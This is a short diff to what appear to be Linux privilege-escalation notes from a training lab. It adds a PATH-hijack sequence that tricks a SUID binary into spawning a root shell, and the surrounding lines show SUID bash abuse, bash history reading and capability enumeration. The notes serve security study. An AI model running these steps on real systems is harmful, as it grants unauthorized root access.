@@ -23,6 +23,12 @@ cat ~/.bash_history
 * Exploit `ls -l /bin/bash` `/bin/bash -p`
 * `apt list --upgradable`
 * Worth to mention, try both with/without `sudo`. Like `nmap --interactive`
+### Missing part from the above lab
+```
+user@debian:~$ echo "/bin/bash" > service
+user@debian:~$ chmod +x service 
+user@debian:~$ PATH=.:$PATH /usr/local/bin/suid-env
+```
 ### Capability
 ```
 getcap -r / 2>/dev/null
